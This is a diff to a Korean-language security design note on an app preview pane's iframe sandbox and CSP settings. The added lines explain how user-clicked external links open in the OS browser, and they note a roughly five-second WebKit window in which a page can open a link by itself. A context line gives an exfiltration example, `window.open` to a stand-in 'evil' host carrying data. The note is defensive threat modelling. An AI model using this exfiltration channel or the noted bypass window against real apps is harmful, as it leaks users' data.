@@ -243,6 +243,10 @@ Content-Security-Policy:
 
 - `allow-popups` 제거 → `window.open('https://evil/?d=…')` 유출 채널 차단. 프리뷰 페이지가
   팝업을 여는 정상 시나리오는 드물다.
+  - 대신 **사용자가 누른** 외부 링크는 OS 기본 브라우저로 연다(2026-12-28). 서버가 HTML 끝에 붙인 스크립트
+    (`preview.rs` `LINK_BRIDGE`)가 앱 창에 알리고, 앱은 메시지에 실려 온 **보낸 쪽**의 `userActivation` 이 켜져 있을 때만
+    연다(`usePreviewExternalLinks.ts`) — 페이지가 스스로 보낸 메시지로는 열리지 않는다. WebKit(macOS · Linux)은 이 값을 싣지
+    못해 앱 창의 상태로 대신한다: 앱을 누른 뒤 약 5초 안에는 페이지가 스스로 링크 하나를 열 수 있다(실기 필수).
 - `allow-modals` 제거 → 프리뷰의 `alert()`가 **앱 webview를 블로킹하는 사고**를 예방하는 부수 이득.
 - `allow-forms` 제거 → `form-action 'none'`과 중복이나 명시적으로 좁힌다.
 - `allow-same-origin`은 **유지**한다. 제거하면 문서가 opaque origin이 돼 `fetch('./data.json')`이
